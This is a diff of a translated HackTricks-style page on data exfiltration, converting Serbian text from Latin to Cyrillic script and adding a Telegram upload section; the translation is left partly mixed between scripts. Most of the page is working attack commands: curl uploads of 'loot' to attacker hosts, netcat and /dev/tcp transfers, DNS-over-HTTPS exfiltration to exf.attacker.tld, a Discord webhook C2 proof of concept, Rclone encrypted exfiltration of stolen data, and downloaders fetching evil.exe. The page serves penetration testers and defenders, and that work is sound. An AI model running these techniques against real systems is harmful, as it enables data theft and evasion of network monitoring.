@@ -1,19 +1,19 @@
-# <span class="translation-source-anchor" id="exfiltration"></span>Eksfiltracija
+# <span class="translation-source-anchor" id="exfiltration"></span>Ексфилтрација
 
 {{#include ../banners/hacktricks-training.md}}
 
 > [!TIP]
-> Za primer od početka do kraja koji prikazuje pripremu prikupljenog materijala u `C:\Users\Public` i njegovu eksfiltraciju pomoću Rclone-a radi oponašanja legitimnih rezervnih kopija, pogledajte tok rada u nastavku.
+> За пример од почетка до краја о смештању украдених података у `C:\Users\Public` и њиховој ексфилтрацији помоћу Rclone-а ради опонашања легитимних резервних копија, погледајте поступак у наставку.
 
 {{#ref}}
 ../windows-hardening/windows-local-privilege-escalation/dll-hijacking/advanced-html-staged-dll-sideloading.md
 {{#endref}}
 
-## <span class="translation-source-anchor" id="commonly-whitelisted-domains-to-exfiltrate-information"></span>Često stavljeni na belu listu domeni za eksfiltraciju informacija
+## <span class="translation-source-anchor" id="commonly-whitelisted-domains-to-exfiltrate-information"></span>Често стављани на белу листу домени за ексфилтрацију информација
 
-Posetite [https://lots-project.com/](https://lots-project.com/) da biste pronašli domene koji se često stavljaju na belu listu i koji se mogu zloupotrebiti
+Погледајте [https://lots-project.com/](https://lots-project.com/) да бисте пронашли често стављане на белу листу домене који се могу злоупотребити
 
-## <span class="translation-source-anchor" id="copypaste-base64"></span>Kopiraj\&nalepi Base64
+## <span class="translation-source-anchor" id="copypaste-base64"></span>Копирај\&налепи Base64
 
 **Linux**
 
@@ -57,11 +57,11 @@ Start-BitsTransfer -Source $url -Destination $output
 Start-BitsTransfer -Source $url -Destination $output -Asynchronous
 ```
 
-### <span class="translation-source-anchor" id="upload-files"></span>Otpremanje datoteka
+### <span class="translation-source-anchor" id="upload-files"></span>Отпремање датотека
 
 - [**SimpleHttpServerWithFileUploads**](https://gist.github.com/UniIsland/3346170)
-- [**SimpleHttpServer koji ispisuje GET i POST zahteve (kao i zaglavlja)**](https://gist.github.com/carlospolop/209ad4ed0e06dd3ad099e2fd0ed73149)
-- Python modul [uploadserver](https://pypi.org/project/uploadserver/):
+- [**SimpleHttpServer који исписује GET и POST захтеве (укључујући и заглавља)**](https://gist.github.com/carlospolop/209ad4ed0e06dd3ad099e2fd0ed73149)
+- Python модул [uploadserver](https://pypi.org/project/uploadserver/):
 
 ```bash
 # Listen to files
@@ -76,7 +76,7 @@ curl -X POST http://HOST/upload -H -F 'files=@file.txt'
 # curl -X POST http://HOST/upload -H -F 'files=@file.txt' -u hello:world
 ```
 
-### **HTTPS server**
+### <span class="translation-source-anchor" id="https-server"></span>**HTTPS сервер**
 
 ```python
 # from https://gist.github.com/dergachev/7028596
@@ -121,7 +121,7 @@ if __name__ == "__main__":
 
 ### HTTP/3 / QUIC
 
-Ako su kontrole izlaznog saobraćaja podešene za inspekciju klasičnog **TCP/443**, ali su popustljive prema **UDP/443**, forsiranje protokola **HTTP/3** može preusmeriti prenos na **QUIC** umesto na TLS preko TCP-a. Napadački endpoint mora da podržava HTTP/3 (na primer, obrnuti proksi ili endpoint za otpremanje koji već oglašava `Alt-Svc: h3`).
+Ако су контроле излазног саобраћаја подешене за проверу класичног **TCP/443** , али су попустљиве према **UDP/443**, наметање протокола **HTTP/3** може да усмери пренос преко **QUIC** -а уместо преко TLS-а преко TCP-а. Нападачка крајња тачка мора да има изворну подршку за HTTP/3 (на пример, обрнути прокси или крајња тачка за отпремање која већ оглашава `Alt-Svc: h3`).
 
 ```bash
 # Strict: fail if QUIC/H3 is not available
@@ -135,13 +135,13 @@ curl --alt-svc /tmp/altsvc.cache https://attacker-h3.example/
 curl --alt-svc /tmp/altsvc.cache -T loot.7z https://attacker-h3.example/upload
 ```
 
-Istraživački rad iz 2025. godine (QUIC-Exfil) utvrdio je da QUIC-ova šifrovana zaglavlja i dinamičke promene adresa mogu da otežaju otkrivanje eksfiltracije na nivou zaštitnog zida u većoj meri nego kanali zasnovani na TLS-u ili DNS-u, i demonstrirao metod adrese koju preferira server, a koji prikriva eksfiltraciju kao migraciju veze na strani servera.<sup>[[9]](#references)</sup>
+Истраживачки рад из 2025. (QUIC-Exfil) утврдио је да QUIC-ова шифрована заглавља и динамичке промене адресе могу да отежају откривање ексфилтрације на нивоу заштитног зида у поређењу са каналима заснованим на TLS-у или DNS-у, и представио метод са адресом коју преферира сервер, а који прикрива ексфилтрацију као миграцију везе на страни сервера.<sup>[[9]](#references)</sup>
 
-### <span class="translation-source-anchor" id="pre-signed--delegated-object-storage-uploads"></span>Unapred potpisana otpremanja u skladište objekata / delegirana otpremanja
+### <span class="translation-source-anchor" id="pre-signed--delegated-object-storage-uploads"></span>Отпремање у складиште објеката помоћу унапред потписаних URL-ова / делегирањем
 
-Kada možete da izdate ili pribavite **potpisani URL** sa kratkim rokom važenja, žrtvi je potreban samo uobičajeni HTTPS klijent. Tako se izbegava instaliranje cloud SDK-ova ili čuvanje dugotrajnih akreditiva na hostu.<sup>[[8]](#references)</sup> To se takođe može stopiti sa uobičajenim saobraćajem ka skladištu objekata.
+Када можете да генеришете или добијете краткотрајни **потписани URL**, жртви је потребан само уобичајени HTTPS клијент. Тиме се избегава инсталирање SDK-ова за облак или дуготрајних акредитива на рачунару.<sup>[[8]](#references)</sup> Ово такође може да се стопи са уобичајеним саобраћајем складишта објеката.
 
-**Linux / macOS (unapred potpisani AWS S3 `PUT`)**
+**Linux / macOS (унапред потписани AWS S3 `PUT`)**
 
 ```bash
 curl -X PUT -T loot.7z \
@@ -149,7 +149,7 @@ curl -X PUT -T loot.7z \
   'https://bucket.s3.amazonaws.com/case123/loot.7z?<presigned-query>'
 ```
 
-**Windows PowerShell (AWS S3 unapred potpisani `PUT`)**
+**Windows PowerShell (унапред потписани AWS S3 `PUT`)**
 
 ```powershell
 Invoke-WebRequest -Method Put -InFile .\loot.7z `
@@ -166,15 +166,15 @@ curl -X PUT --data-binary @loot.7z \
   'https://acct.blob.core.windows.net/container/loot.7z?<sas>'
 ```
 
-Beleške:
-- Unapred potpisani URL-ovi / SAS tokeni obično ograničavaju **putanju**, **HTTP metod** i **vreme isteka**.<sup>[[8]](#references)[[10]](#references)</sup>
-- Za Azure Blob `Put Blob`, `x-ms-blob-type: BlockBlob` je obavezan.<sup>[[10]](#references)</sup>
-- Ovaj obrazac dobro funkcioniše sa `curl`, `Invoke-WebRequest` ili bilo kojim prilagođenim implantom koji može da pošalje sirovi HTTPS `PUT`.
+Notes:
+- Унапред потписани URL-ови / SAS токени обично ограничавају **путању**, **HTTP метод** и **време истека**.<sup>[[8]](#references)[[10]](#references)</sup>
+- За Azure Blob `Put Blob`, `x-ms-blob-type: BlockBlob` је обавезан.<sup>[[10]](#references)</sup>
+- Овај образац добро функционише са `curl`, `Invoke-WebRequest` или било којим прилагођеним имплантом који може да пошаље сирови HTTPS `PUT` захтев.
 
 ### goshs
 
-[goshs](https://github.com/patrickhener/goshs) je zamena koja se sastoji od jedne binarne datoteke za `python3 -m http.server`.<sup>[[4]](#references)</sup>
-Podržava otpremanje, preuzimanje, WebDAV, SFTP, SMB, TLS, autentifikaciju, linkove za deljenje i OOB funkcije za saradnju (DNS, SMTP, hvatanje NTLM heševa).<sup>[[4]](#references)</sup>
+[goshs](https://github.com/patrickhener/goshs) је замена у облику једне бинарне датотеке за `python3 -m http.server`.<sup>[[4]](#references)</sup>
+Подржава отпремање, преузимање, WebDAV, SFTP, SMB, TLS, аутентификацију, везе за дељење и функције за сарадњу ван опсега (DNS, SMTP, прикупљање NTLM хешева).<sup>[[4]](#references)</sup>
 
 ```bash
 # Serve current directory on port 8000
@@ -205,16 +205,16 @@ goshs -smtp -smtp-domain [REDACTED]
 goshs -tunnel
 ```
 
-## <span class="translation-source-anchor" id="webhooks-discordslackteams-for-c2--data-exfiltration"></span>Webhookovi (Discord/Slack/Teams) za C2 i eksfiltraciju podataka
+## <span class="translation-source-anchor" id="webhooks-discordslackteams-for-c2--data-exfiltration"></span>Веб-хукови (Discord/Slack/Teams) за C2 и ексфилтрацију података
 
-Webhookovi su HTTPS krajnje tačke samo za upis koje prihvataju JSON i opcionalne delove datoteka. Često su dozvoljeni za pouzdane SaaS domene i ne zahtevaju OAuth/API ključeve, što ih čini korisnim za beaconing i eksfiltraciju uz malo prepreka.<sup>[[5]](#references)[[6]](#references)</sup>
+Веб-хукови су HTTPS крајње тачке само за упис које прихватају JSON и опционалне делове датотека. Обично су дозвољени ка доменима поузданих SaaS услуга и не захтевају OAuth/API кључеве, што их чини корисним за једноставно слање сигнала и ексфилтрацију.<sup>[[5]](#references)[[6]](#references)</sup>
 
 Ključne ideje:
-- Krajnja tačka: Discord koristi https://discord.com/api/webhooks/<id>/<token>
-- POST multipart/form-data sa delom pod nazivom payload_json koji sadrži {"content":"..."} i opcionalnim delom ili delovima datoteke pod nazivom file.
-- Obrazac operatorske petlje: periodični beacon -> izviđanje direktorijuma -> ciljano iznošenje datoteka -> ispis izviđanja -> spavanje. HTTP 204 NoContent/200 OK potvrđuju isporuku.
+- Крајња тачка: Discord користи https://discord.com/api/webhooks/<id>/<token>
+- Пошаљите POST multipart/form-data са делом под називом payload_json који садржи {"content":"..."} и опционалним делом(овима) датотеке под називом file.
+- Образац циклуса оператера: периодично слање сигнала -> извиђање директоријума -> циљана ексфилтрација датотека -> извоз извиђања -> пауза. HTTP 204 NoContent/200 OK потврђују испоруку.
 
-PowerShell PoC (Discord):
+PowerShell dokaz koncepta (Discord):
 
 ```powershell
 # 1) Configure webhook and optional target file
@@ -284,32 +284,44 @@ while ($true) {
 }
 ```
 
-Beleške:
-- Slični obrasci važe i za druge platforme za saradnju (Slack/Teams) koje koriste dolazne webhookove; prilagodite URL i JSON šemu u skladu s tim.
-- Za DFIR analizu artefakata keša aplikacije Discord Desktop i oporavak webhook/API podataka, pogledajte povezanu stranicu u nastavku.<sup>[[7]](#references)</sup>
+Notes:
+- Слични обрасци важе и за друге платформе за сарадњу (Slack/Teams) које користе њихове долазне веб-хукове; прилагодите URL и JSON шему у складу с тим.
+- За DFIR артефаката кеша Discord Desktop-а и опоравак веб-хукова/API-ја погледајте сродну страницу испод.<sup>[[7]](#references)</sup>
 
 {{#ref}}
 ../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/discord-cache-forensics.md
 {{#endref}}
 
-## <span class="translation-source-anchor" id="registry-artifacts-as-a-return-channel"></span>Artefakti registra kao povratni kanal
+## <span class="translation-source-anchor" id="telegram-bot-api-file-upload"></span>Отпремање датотека преко Telegram Bot API-ја
 
-Kada se kod već izvršava u procesu izgradnje ili radniku za dokumentaciju i može da se autentifikuje u registar paketa, sam registar može da posluži kao povratni kanal. U primerima GemStuffer, jedan payload je izgradio **novi gem** sa preuzetim datotekama odgovora i pokušao da ga otpremi putem RubyGems-ovog `/api/v1/gems`; drugi je upisao preuzeti odgovor u `README.md`, uklonio njegov `.yardopts` učitavač i pokušao da objavi **novu verziju istog gema**. Ovo se razlikuje od kuke koja se aktivira tokom instalacije i zahteva važeće akreditive za objavljivanje i pristup spoljnim registrima.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+Датотеке у припреми могу да се архивирају и пошаљу преко HTTPS-а у Telegram ћаскање помоћу методе Bot API-ја `sendDocument`. У наведеном случају овај канал је коришћен за ексфилтрацију архиве.<sup>[[16]](#references)[[17]](#references)</sup>
 
-Druga varijanta koristila je **konfiguraciju webhookova registra kao skladište**, a ne kao odlazni callback. Komprimovala je odgovor pomoću zlib-a, kodirala ga u URL-safe Base64, uklonila dopunu i podelila ga na numerisane URL segmente dužine do 220 znakova. Uz ključ koji dozvoljava upravljanje webhookovima, `POST /api/v1/web_hooks` prihvata `gem_name` i `url`; `GET /api/v1/web_hooks.json` prikazuje sačuvane URL-ove za taj nalog. Numerisani segmenti i oznaka za kraj omogućavaju ovlašćenom čitaocu da rekonstruiše podatke. Host `example.com` u primeru bio je samo čuvar mesta unutar sačuvane vrednosti, a ne dokaz da C2 krajnja tačka radi ili da je isporuka uspešna.<sup>[[13]](#references)[[14]](#references)</sup>
+Пошиљаоцу су потребни важећи токен бота и одредишно ћаскање у које бот може да шаље поруке. Наведите ћаскање као `chat_id`, а локалну архиву као поље `document` у multipart/form-data захтеву. Хостовани API тренутно ограничава документе на 50 MB; проверите JSON поље `ok` да бисте разликовали успех од API грешке.<sup>[[18]](#references)</sup>
+
+```bash
+curl -sS -X POST "https://api.telegram.org/bot${BOT_TOKEN}/sendDocument" \
+  -F "chat_id=${CHAT_ID}" \
+  -F 'document=@./archive.zip'
+```
+
+## <span class="translation-source-anchor" id="registry-artifacts-as-a-return-channel"></span>Артефакти регистра као повратни канал
+
+Када се код већ извршава у раднику за изградњу или документацију и може да се аутентификује на регистру пакета, сам регистар може да служи као повратни канал. У примерима GemStuffer, један корисни терет је направио **нови gem** са преузетим датотекама одговора и покушао да га отпреми преко RubyGems-а `/api/v1/gems`; други је уписао преузети одговор у `README.md`, уклонио његов учитавач `.yardopts`, и покушао да објави **нову верзију истог gem-а**. Ovo se razlikuje od kuke koja se pokreće tokom instalacije i zahteva važeće akreditive za objavljivanje i pristup registru preko odlazne veze.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+
+Druga varijanta koristila je **konfiguraciju webhookova registra kao skladište**, a ne kao odlazni povratni poziv. Kompresovala je odgovor pomoću zlib-a, kodirala ga u URL-bezbednom Base64 formatu, uklonila dopunu i podelila ga u numerisane URL segmente od najviše 220 znakova. Uz ključ kojem je dozvoljeno upravljanje webhookovima, `POST /api/v1/web_hooks` prihvata `gem_name` i `url`; `GET /api/v1/web_hooks.json` prikazuje sačuvane URL-ove za taj nalog. Numerisani segmenti i završni marker omogućavaju ovlašćenom čitaocu da rekonstruiše podatke. Host `example.com` u primeru bio je samo zamenski tekst unutar sačuvane vrednosti, a ne dokaz da je krajnja tačka C2 funkcionalna ili da je isporuka uspela.<sup>[[13]](#references)[[14]](#references)</sup>
 
 ```text
 POST /api/v1/web_hooks   gem_name=<owned-gem>&url=https://example.com/A000/<chunk>/
 GET  /api/v1/web_hooks.json   # read stored URLs using the same account's key
 ```
 
-Za početnu [putanju izvršavanja YARD `.yardopts`](../pentesting-web/dependency-confusion.md#related-pattern-package-controlled-documentation-builds), kanal putem registra predstavlja samo mogućnost nakon izvršavanja. Uspešan `POST` ili kasniji čitljiv artefakt mora se zasebno uočiti; navedeni primeri uglavnom prikazuju pokušaje objavljivanja i registracije.<sup>[[12]](#references)[[13]](#references)</sup>
+Za početnu putanju izvršavanja [YARD datoteke `.yardopts`](../pentesting-web/dependency-confusion.md#related-pattern-package-controlled-documentation-builds), kanal registra predstavlja samo mogućnost nakon izvršavanja. Uspešan `POST` ili naknadno dostupan artefakt mora se zasebno uočiti; navedeni uzorci uglavnom prikazuju pokušaje objavljivanja i registracije.<sup>[[12]](#references)[[13]](#references)</sup>
 
-## <span class="translation-source-anchor" id="windows-registry-values-for-staging-and-return"></span>Vrednosti Windows registra za privremeno skladištenje i vraćanje
+## <span class="translation-source-anchor" id="windows-registry-values-for-staging-and-return"></span>Vrednosti Windows registra za privremeno smeštanje i povrat
 
-Uz izvršavanje koda na Windows hostu i dozvolu za upisivanje u ključ HKLM, sadržaj datoteka može se privremeno smestiti u vrednosti `REG_SZ`, umesto u zasebne datoteke. U opisanom postupku, PowerShell je izabrao do 40 datoteka prema ekstenziji i veličini, Base64-kodirao ih i sačuvao putanju svake originalne datoteke i njen kodirani sadržaj u numerisanoj vrednosti pod `HKLM:\SOFTWARE`. Takođe je upisao vrednost sa brojem datoteka. Ovo je **lokalno privremeno skladištenje**, a ne eksfiltracija putem samog registra; izveštaj opisuje zasebno kopiranje putem SMB-a i HTTP otpremanje.<sup>[[15]](#references)</sup>
+Uz izvršavanje koda na Windows hostu i dozvolu za upis HKLM ključa, sadržaj datoteka može se privremeno smestiti u vrednosti `REG_SZ` umesto u zasebne datoteke. U opisanom postupku, PowerShell je izabrao do 40 datoteka prema ekstenziji i veličini, kodirao ih u Base64 i sačuvao originalnu putanju i kodirani sadržaj svake datoteke u numerisanoj vrednosti pod `HKLM:\SOFTWARE`. Upisao je i vrednost sa brojem. Ovo je **lokalno privremeno smeštanje**, a ne eksfiltracija koju obavlja sam registar; u izveštaju se opisuju zasebne SMB kopije i HTTP otpremanje.<sup>[[15]](#references)</sup>
 
-Isti izveštaj opisuje zaseban pokušaj korišćenja rezervnih akreditiva koji je izveden preko DCOM/CIM-a i koristio Remote Registry za vraćanje rezultata iz `HKLM\SOFTWARE\VC31`. Ishod nije bio poznat. Skraćeni primer ispod prikazuje obrazac privremenog skladištenja finansijskih datoteka, a ne ranije opisani način vraćanja rezultata.<sup>[[15]](#references)</sup>
+Isti izveštaj opisuje zaseban pokušaj upotrebe rezervnih akreditiva koji je izvršen preko DCOM/CIM-a i koristio je Remote Registry za vraćanje rezultata iz `HKLM\SOFTWARE\VC31`. Ishod nije bio poznat. Skraćeni primer u nastavku prikazuje obrazac privremenog smeštanja finansijskih datoteka, a ne raniju putanju vraćanja.<sup>[[15]](#references)</sup>
 
 ```powershell
 $files = Get-ChildItem '<share>' -Recurse -File | Where-Object {
@@ -327,15 +339,15 @@ foreach ($f in $files) {
 New-ItemProperty -Path HKLM:\SOFTWARE -Name FINCOUNT -Value $n -PropertyType String -Force | Out-Null
 ```
 
-Nazivi vrednosti su proizvoljni. U ovom obrascu brojač se uvećava **pre** provere veličine kodiranja. Prijavljena skripta je takođe potiskivala greške pri upisu. Dakle, `FINCOUNT` beleži razmatrane datoteke, a ne nužno upisane vrednosti; proverite koje vrednosti zaista postoje.<sup>[[15]](#references)</sup> Za drugačiju putanju povratka pogledajte [Impacket WMI output retrieval](../windows-hardening/lateral-movement/wmiexec.md#impacket-wmi-output-retrieval).
+Nazivi vrednosti su proizvoljni. U ovom obrascu, brojač se uvećava **pre** provere veličine kodiranog sadržaja. Opisani skript je takođe potiskivao greške pri upisu. Dakle, `FINCOUNT` beleži datoteke koje su uzete u obzir, ne nužno i vrednosti koje su upisane; proverite koje vrednosti zaista postoje.<sup>[[15]](#references)</sup> Za drugu putanju vraćanja, pogledajte [preuzimanje WMI izlaza pomoću Impacket-a](../windows-hardening/lateral-movement/wmiexec.md#impacket-wmi-output-retrieval).
 
-## <span class="translation-source-anchor" id="rclone-cloudobject-storage-exfiltration"></span>Rclone (eksfiltracija preko oblaka/skladišta objekata)
+## <span class="translation-source-anchor" id="rclone-cloudobject-storage-exfiltration"></span>Rclone (eksfiltracija u oblak/skladište objekata)
 
-Savremeni operateri često **privremeno smeštaju ukradene podatke lokalno**, a zatim koriste [Rclone](https://rclone.org/) kako bi prenos izgledao kao uobičajen zadatak pravljenja rezervne kopije ili sinhronizacije. Praktičan obrazac je:
+Savremeni operateri često **privremeno smeštaju ukradene podatke lokalno** , a zatim koriste [Rclone](https://rclone.org/) kako bi prenos izgledao kao uobičajen posao pravljenja rezervne kopije ili sinhronizacije. Praktičan obrazac je:
 
-1. Uobičajeni udaljeni resurs (`s3`, `webdav`, `drive`, `mega`, ...)
-2. Omotač `crypt` tako da se **sadržaj i nazivi datoteka šifruju na strani klijenta**
-3. Opcionalni omotač `chunker` ako dobavljač nameće ograničenja veličine objekata ili želite manje jedinice za otpremanje
+1. Uobičajeni udaljeni servis (`s3`, `webdav`, `drive`, `mega`, ...)
+2. Omotač `crypt` kako bi **sadržaj i nazivi datoteka bili šifrovani na klijentskoj strani**
+3. Opcioni omotač `chunker` ako dobavljač postavlja ograničenja veličine objekata ili želite manje jedinice za otpremanje
 
 ```bash
 # 1) Create the storage backend remote (interactive)
@@ -353,11 +365,11 @@ rclone copy /loot secret:$(hostname)-$(date +%F) \
 # If you created the chunker wrapper, upload to overlay:... instead
 ```
 
-Beleške:
-- `crypt` može da šifruje i sadržaj datoteka i nazive.<sup>[[3]](#references)</sup>
+Notes:
+- `crypt` može da šifruje i sadržaj i nazive datoteka.<sup>[[3]](#references)</sup>
 - `chunker` transparentno deli velike datoteke i ponovo ih sastavlja prilikom preuzimanja.<sup>[[11]](#references)</sup>
-- `rclone.conf` čuva tajne `crypt` u **zamagljenom** obliku, koji ne pruža snažnu zaštitu podataka u mirovanju.<sup>[[3]](#references)</sup> Za kratkotrajne operacije, prednost dajte namenskoj privremenoj konfiguraciji i uklonite je nakon toga. Ako morate da je zadržite duže, prednost dajte šifrovanom rukovanju konfiguracijom (`RCLONE_CONFIG_PASS` / `--password-command`) umesto da ostavite nezaštićeni `rclone.conf` na disku.<sup>[[11]](#references)</sup>
-- Ako cilj već sinhronizuje **OneDrive**, **Google Drive** ili **Dropbox**, kopiranje prikupljenih podataka u sinhronizovani direktorijum može da iskoristi već odobreni klijent, umesto da se na sistem prenosi novi binarni fajl.
+- `rclone.conf` čuva tajne podatke za `crypt` u **zamagljenom** obliku, što ne pruža snažnu zaštitu podataka u mirovanju.<sup>[[3]](#references)</sup> Za kratkotrajne operacije, koristite namensku privremenu konfiguraciju i uklonite je nakon toga. Ako morate da ga čuvate duže, prednost dajte šifrovanom rukovanju konfiguracijom (`RCLONE_CONFIG_PASS` / `--password-command`) umesto da ostavite nezaštićen `rclone.conf` na disku.<sup>[[11]](#references)</sup>
+- Ako se na odredištu već sinhronizuju **OneDrive**, **Google Drive** ili **Dropbox**, kopiranje ukradenih podataka u sinhronizovani direktorijum može da iskoristi već odobreni klijent, umesto da se ubacuje novi program za prenos.
 
 {{#ref}}
 ../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/local-cloud-storage.md
@@ -365,21 +377,21 @@ Beleške:
 
 ## FTP
 
-### FTP server (python)
+### FTP server (Python)
 
 ```bash
 pip3 install pyftpdlib
 python3 -m pyftpdlib -p 21
 ```
 
-### FTP server (NodeJS)
+### <span class="translation-source-anchor" id="ftp-server-nodejs"></span>FTP сервер (NodeJS)
 
 ```
 sudo npm install -g ftp-srv --save
 ftp-srv ftp://0.0.0.0:9876 --root /tmp
 ```
 
-### FTP server (pure-ftp)
+### <span class="translation-source-anchor" id="ftp-server-pure-ftp"></span>FTP сервер (pure-ftp)
 
 ```bash
 apt-get update && apt-get install pure-ftp
@@ -399,7 +411,7 @@ chown -R ftpuser:ftpgroup /ftphome/
 /etc/init.d/pure-ftpd restart
 ```
 
-### <span class="translation-source-anchor" id="windows-client"></span>**Windows** klijent
+### <span class="translation-source-anchor" id="windows-client"></span>Klijent za **Windows**
 
 ```bash
 #Work well with python. With pure-ftp use fusr:ftp
@@ -423,7 +435,7 @@ kali_op2> smbserver.py -smb2support name /path/folder # Share a folder
 impacket-smbserver -smb2support -user test -password test test `pwd`
 ```
 
-Ili napravite SMB deljeni resurs **pomoću programa Samba**:
+Ili napravite SMB deljeni direktorijum **pomoću Sambe**:
 
 ```bash
 apt-get install samba
@@ -451,7 +463,7 @@ WindPS-2> cd new_disk:
 ```
 
 ### goshs
-[goshs](https://github.com/patrickhener/goshs) je alternativa u obliku jedne binarne datoteke koja deli datoteke preko SMB-a i hvata NTLM hash-ove klijenata koji se povezuju.<sup>[[4]](#references)</sup>
+[goshs](https://github.com/patrickhener/goshs) je alternativa u obliku jedne izvršne datoteke koja deli datoteke preko SMB-a i prikuplja NTLM heševe od klijenata koji se povežu.<sup>[[4]](#references)</sup>
 
 ```bash
 # Start SMB server with NTLM hash capture
@@ -471,7 +483,7 @@ scp <username>@<Attacker_IP>:<directory>/<filename>
 
 ## SSHFS
 
-Ako žrtva ima SSH, napadač može da montira direktorijum sa žrtvine mašine na mašinu napadača.
+Ako žrtva ima SSH, napadač može da montira direktorijum sa računara žrtve na svoj računar.
 
 ```bash
 sudo apt-get install sshfs
@@ -488,14 +500,14 @@ nc -vn <IP> 4444 < exfil_file
 
 ## /dev/tcp
 
-### <span class="translation-source-anchor" id="download-file-from-victim"></span>Preuzimanje datoteke sa žrtve
+### <span class="translation-source-anchor" id="download-file-from-victim"></span>Preuzimanje datoteke sa računara žrtve
 
 ```bash
 nc -lvnp 80 > file #Inside attacker
 cat /path/file > /dev/tcp/10.10.10.10/80 #Inside victim
 ```
 
-### <span class="translation-source-anchor" id="upload-file-to-victim"></span>Otpremanje datoteke žrtvi
+### <span class="translation-source-anchor" id="upload-file-to-victim"></span>Otpremanje datoteke na računar žrtve
 
 ```bash
 nc -w5 -lvnp 80 < file_to_send.txt # Inside attacker
@@ -528,7 +540,7 @@ sniff(iface="tun0", prn=process_packet)
 
 ## <span class="translation-source-anchor" id="dns-over-https-doh"></span>DNS preko HTTPS-a (DoH)
 
-Ako je klasični UDP/53 DNS upadljiv ili blokiran, ali je odlazni HTTPS uglavnom dozvoljen, uobičajeni obrazac eksfiltracije putem DNS oznaka može se umotati u **DoH** zahteve upućene javnom resolveru. Svaku oznaku zadržite znatno kraćom od DNS ograničenja od 63 bajta i koristite alfabet bezbedan za DNS, kao što je Base32.
+Ako je klasični UDP/53 DNS promet upadljiv ili blokiran, a odlazni HTTPS je uglavnom dozvoljen, uobičajeni obrazac eksfiltracije putem DNS oznaka može da se prenese kroz **DoH** zahteve ka javnom razrešivaču. Neka svaka oznaka bude znatno kraća od DNS ograničenja od 63 bajta i koristite skup znakova bezbedan za DNS, kao što je Base32.
 
 ```bash
 # Encode -> split into DNS-safe labels -> send via DoH
@@ -541,13 +553,13 @@ base32 -w0 /tmp/loot.bin | tr -d '=' | tr 'A-Z' 'a-z' | fold -w32 | \
   done
 ```
 
-Na autoritativnom DNS serveru za `exf.attacker.tld`, sortirajte upite prema numeričkom prefiksu i rekonstrušite Base32 tok. Tako se prenos odvija preko HTTPS-a do resolvera, umesto preko klasičnog DNS-a UDP/53.<sup>[[2]](#references)</sup>
+На ауторитативном DNS серверу за `exf.attacker.tld`, сортирајте упите према нумеричком префиксу и реконструишите Base32 ток. Тако се пренос одвија преко HTTPS-а до резолвера, а не преко класичног DNS-а на UDP/53.<sup>[[2]](#references)</sup>
 
-Za alate za potpuno dvosmerno DNS tunelovanje (`iodine`, `dnscat2` itd.) pogledajte [stranicu o tunelovanju](tunneling-and-port-forwarding.md).
+За алате за двосмерно тунеловање кроз DNS (`iodine`, `dnscat2` итд.) погледајте [страницу о тунеловању](tunneling-and-port-forwarding.md).
 
 ## **SMTP**
 
-Ako možete da šaljete podatke na SMTP server, možete da napravite SMTP za njihov prijem pomoću pythona:
+Ако можете да шаљете податке SMTP серверу, можете да направите SMTP сервер за њихов пријем помоћу Python-а:
 
 ```bash
 sudo python -m smtpd -n -c DebuggingServer :25
@@ -555,15 +567,15 @@ sudo python -m smtpd -n -c DebuggingServer :25
 
 ### goshs
 
-[goshs](https://github.com/patrickhener/goshs) može brzo da pokrene SMTP server za primanje povratnih poziva e-poštom u scenarijima OOB eksfiltracije.<sup>[[4]](#references)</sup>
+[goshs](https://github.com/patrickhener/goshs) може брзо да покрене SMTP сервер за прихватање повратних е-порука током сценарија ексфилтрације ван опсега.<sup>[[4]](#references)</sup>
 
 ```bash
 # Start SMTP callback server
 goshs -smtp -smtp-domain [REDACTED]
 ```
 
-Primljeni imejlovi i povratni pozivi prikazuju se direktno u izlazu terminala.
-Može se kombinovati sa DNS serverom za povratne pozive radi potpune OOB pokrivenosti:
+Примљене е-поруке и повратни позиви приказују се директно у излазу терминала.
+Може се комбиновати са DNS сервером за повратне позиве ради потпуног покривања ван опсега:
 
 ```bash
 # DNS + SMTP combined
@@ -572,9 +584,9 @@ goshs -dns -dns-ip 10.10.10.10 -smtp -smtp-domain [REDACTED]
 
 ## TFTP
 
-Podrazumevano u XP-u i 2003 (u ostalima ga treba izričito dodati tokom instalacije)
+Подразумевано у XP-у и 2003-у (у другим верзијама мора се изричито додати током инсталације)
 
-U Kali-ju **pokrenite TFTP server**:
+У Kali-ју **покрените TFTP сервер**:
 
 ```bash
 #I didn't get this options working and I prefer the python option
@@ -583,14 +595,14 @@ atftpd --daemon --port 69 /tftp
 cp /path/tp/nc.exe /tftp
 ```
 
-**TFTP server u Pythonu:**
+**TFTP сервер у Python-у:**
 
 ```bash
 pip install ptftpd
 ptftpd -p 69 tap0 . # ptftp -p <PORT> <IFACE> <FOLDER>
 ```
 
-Na **žrtvi** se povežite sa Kali serverom:
+На **жртви** се повежите са Kali сервером:
 
 ```bash
 tftp -i <KALI-IP> get nc.exe
@@ -598,7 +610,7 @@ tftp -i <KALI-IP> get nc.exe
 
 ## PHP
 
-Preuzmite datoteku pomoću jednolinijske PHP naredbe:
+Преузмите датотеку помоћу PHP једнолинијске команде:
 
 ```bash
 echo "<?php file_put_contents('nameOfFile', fopen('http://192.168.1.102/file', 'r')); ?>" > down2.php
@@ -646,7 +658,7 @@ cscript wget.vbs http://10.11.0.5/evil.exe evil.exe
 
 ## Debug.exe
 
-Program `debug.exe` ne samo da omogućava pregled binarnih datoteka već ima i **mogućnost da ih ponovo izgradi iz heksadecimalnog zapisa**. To znači da `debug.exe` može da generiše binarnu datoteku ako mu se dostavi njen heksadecimalni zapis. Međutim, važno je napomenuti da debug.exe ima **ograničenje da sastavlja datoteke veličine do 64 kb**.<sup>[[1]](#references)</sup>
+Програм `debug.exe` не омогућава само преглед бинарних датотека већ има и **могућност да их поново изгради из хексадецималног записа**. То значи да, ако му се зада хексадецимални запис бинарне датотеке, `debug.exe` може да генерише ту датотеку. Међутим, важно је напоменути да debug.exe има **ограничење: може да склапа датотеке величине до 64 KB**.<sup>[[1]](#references)</sup>
 
 ```bash
 # Reduce the size
@@ -654,24 +666,25 @@ upx -9 nc.exe
 wine exe2bat.exe nc.exe nc.txt
 ```
 
-Zatim kopirajte i nalepite tekst u Windows shell i biće kreirana datoteka nc.exe.
+Затим копирајте и налепите текст у Windows командну линију и направиће се датотека под називом nc.exe.
 
 ## <span class="translation-source-anchor" id="references"></span>Literatura
 
